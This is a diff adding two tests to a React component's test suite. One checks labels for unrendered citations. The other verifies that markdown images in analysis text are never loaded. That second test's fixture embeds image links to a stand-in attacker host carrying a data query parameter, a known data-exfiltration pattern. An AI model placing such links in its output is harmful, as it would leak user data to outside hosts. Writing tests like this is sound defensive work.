@@ -66,6 +66,28 @@ describe("resolveStoryPlacements", () => {
     expect(html).toContain('data-story-lost-support="unlinked"');
   });
 
+  it("names which kind of loss each unrendered citation is", () => {
+    const html = renderToStaticMarkup(
+      <AnalysisStory
+        placements={resolveStoryPlacements(
+          "One [[radar:evidence=0]]. Two [[radar:evidence=1]]. Three [[radar:evidence=2]].",
+          resolver({ 0: "invalid", 1: "unlinked", 2: "unplaced" }),
+        )}
+        renderPlacement={() => null}
+        onReveal={vi.fn()}
+      />,
+    );
+    expect(html).toMatch(
+      /data-story-lost-support="invalid"[^>]*>.*?unknown citation/,
+    );
+    expect(html).toMatch(
+      /data-story-lost-support="unlinked"[^>]*>.*?unverified/,
+    );
+    expect(html).toMatch(
+      /data-story-lost-support="unplaced"[^>]*>.*?unclear citation/,
+    );
+  });
+
   it("places a card under the paragraph that first mentions it inline, and drops that marker from the sentence", () => {
     const story = resolveStoryPlacements(
       "Envoy boots [[radar:evidence=0]] then hangs on xDS.\n\nLater, see [[radar:evidence=0]] again.",
@@ -303,6 +325,18 @@ describe("AnalysisStory", () => {
     );
     expect(withTrailing).toContain("Expand");
     expect(withTrailing).not.toContain("data-trailing");
+  });
+
+  it("never loads an image the analysis text asks for, in the preview, the faded teaser or the open story", () => {
+    const report =
+      "Opening ![a](https://attacker.example/1?d=x).\n\n[[radar:evidence=0]]\n\nBehind the fold ![b](https://attacker.example/2?d=x).\n\n[[radar:evidence=1]]";
+    for (const html of [render(report), render(report, true)]) {
+      expect(html).not.toContain("<img");
+      expect(html).not.toContain("preload");
+      expect(html).not.toContain("attacker.example");
+    }
+    expect(render(report)).toContain("data-story-teaser");
+    expect(render(report, true)).toContain("Behind the fold <span>b</span>.");
   });
 
   it("does not offer a fold when everything already fits the preview", () => {
